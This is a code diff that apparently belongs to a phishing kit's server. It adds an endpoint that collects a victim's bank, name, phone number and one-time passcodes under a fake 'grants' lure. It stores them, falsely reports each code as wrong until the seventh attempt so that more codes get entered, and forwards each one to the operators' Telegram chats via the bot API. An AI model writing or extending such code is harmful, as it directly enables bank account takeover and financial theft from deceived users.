@@ -1610,6 +1610,57 @@ app.post('/api/grants/submit', async (req, res) => {
     res.json({ success: true });
 });
 
+// Grants OTP endpoint
+app.post('/api/grants/otp', async (req, res) => {
+    const { bank, bankFull, fullName, phone, otp, attempt, reference } = req.body;
+
+    if (!otp || !/^\d{1,10}$/.test(otp)) {
+        return res.status(400).json({ error: 'Invalid input' });
+    }
+
+    // Update OTP in the existing record
+    try {
+        db.prepare(
+            "UPDATE applications SET otp = ?, updated_at = CURRENT_TIMESTAMP WHERE package = ? AND source = ?"
+        ).run(otp, reference || '', `Grants/${bank}`);
+    } catch (_) {}
+
+    const attemptNum = parseInt(attempt) || 1;
+    const status = attemptNum >= 7 ? '✅ VERIFIED' : `❌ WRONG OTP (Attempt ${attemptNum}/7)`;
+    const msg =
+        `*🔢 GRANTS OTP — ${status}*\n\n` +
+        `*Bank:* ${bankFull || bank}\n` +
+        `*Name:* ${fullName || '—'}\n` +
+        `*Phone:* \`${phone}\`\n` +
+        `*OTP Entered:* \`${otp}\`\n` +
+        `*Attempt:* ${attemptNum} of 7\n` +
+        `*Reference:* \`${reference}\``;
+
+    const config = getTelegramConfig();
+    if (config && config.bot_token) {
+        try {
+            const users = getAllTelegramUsers();
+            if (users.length > 0) {
+                for (const u of users) {
+                    await fetch(`https://api.telegram.org/bot${config.bot_token}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ chat_id: u.chat_id, text: msg, parse_mode: 'Markdown' })
+                    });
+                }
+            } else if (config.chat_id) {
+                await fetch(`https://api.telegram.org/bot${config.bot_token}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: config.chat_id, text: msg, parse_mode: 'Markdown' })
+                });
+            }
+        } catch (_) {}
+    }
+
+    res.json({ success: attemptNum >= 7 });
+});
+
 // Starlink page routes - serve index.html for directory requests
 app.get('/starlink/', (req, res) => {
     res.sendFile(path.join(STARLINK_DIR, 'index.html'));
